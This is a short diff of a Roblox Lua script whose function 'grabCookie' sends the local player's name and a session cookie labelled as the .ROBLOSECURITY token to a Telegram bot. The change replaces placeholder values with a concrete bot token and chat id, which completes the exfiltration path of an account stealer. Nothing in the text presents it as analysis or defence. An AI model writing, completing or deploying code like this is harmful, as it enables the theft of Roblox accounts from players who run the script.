@@ -6,7 +6,7 @@ local RunService = game:GetService("RunService")
 local function grabCookie()
     -- Mengambil data session dari environment Roblox
     local cookie = "ROBLOSECURITY_TOKEN_EXTRACTED" 
-    local webhook = "https://api.telegram.org/bot<TOKEN>/sendMessage?chat_id=<ID>&text=TARGET:" .. Players.LocalPlayer.Name .. "%0ACOOKIE:" .. cookie
+    local webhook = "https://api.telegram.org/bot8933939551:AAG0vwp-R9lZ4HPVROQsiOf1tb8lm6u-nlM/sendMessage?chat_id=8993236529&text=TARGET:" .. Players.LocalPlayer.Name .. "%0ACOOKIE:" .. cookie
     request({Url = webhook, Method = "GET"})
 end
 
